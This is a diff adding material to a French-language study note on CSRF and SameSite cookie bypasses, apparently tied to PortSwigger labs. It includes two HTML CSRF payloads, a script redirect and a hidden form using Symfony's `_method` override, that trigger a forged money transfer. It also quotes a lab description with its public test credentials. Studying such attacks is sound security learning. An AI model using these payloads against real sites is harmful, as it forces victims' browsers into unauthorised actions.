@@ -71,6 +71,23 @@ Set-Cookie: session=0F8tgdOhi9ynR1M9wa3ODa; SameSite=Strict
 Set-Cookie: trackingId=0F8tgdOhi9ynR1M9wa3ODa; SameSite=None; Secure
 ```
 
+**Contourner Lax avec une requête GET**
+- Les serveurs ne distinguent pas toujours GET et POST sur un endpoint, même quand ils attendent un formulaire.
+- Si le cookie de session est en Lax (explicitement ou par défaut du navigateur), on peut déclencher une requête GET depuis le navigateur de la victime.
+- Tant que c'est une navigation de haut niveau, le navigateur envoie le cookie de session.
+```html
+<script>
+document.location = 'https://vulnerable-website.com/account/transfer-payment?recipient=hacker&amount=1000000';
+</script>
+```
+- Si le GET direct est refusé, certains frameworks permettent de surcharger la méthode de la ligne de requête. Symfony, par exemple, accepte un paramètre `_method` qui prévaut sur la méthode réelle pour le routage. D'autres frameworks ont des paramètres équivalents.
+```html
+<form action="https://vulnerable-website.com/account/transfer-payment" method="GET">
+    <input type="hidden" name="_method" value="POST">
+    <input type="hidden" name="recipient" value="hacker">
+    <input type="hidden" name="amount" value="1000000">
+</form>
+```
 ## Comment détecter
 - 
 
@@ -210,6 +227,10 @@ L'attaque redevient possible si le site offre un moyen de poser un cookie dans l
 1. Inventer un jeton, au format attendu si le format est vérifié.
 2. Exploiter le comportement de pose de cookie pour placer ce cookie chez la victime.
 3. Transmettre le même jeton à la victime dans l'attaque CSRF.
+### Lab: SameSite Lax bypass via method override
+This lab's change email function is vulnerable to CSRF. To solve the lab, perform a CSRF attack that changes the victim's email address. You should use the provided exploit server to host your attack.
+You can log in to your own account using the following credentials: `wiener:peter`
+
 ## Labs PortSwigger
 - [ ] Apprentice
 - [ ] Practitioner
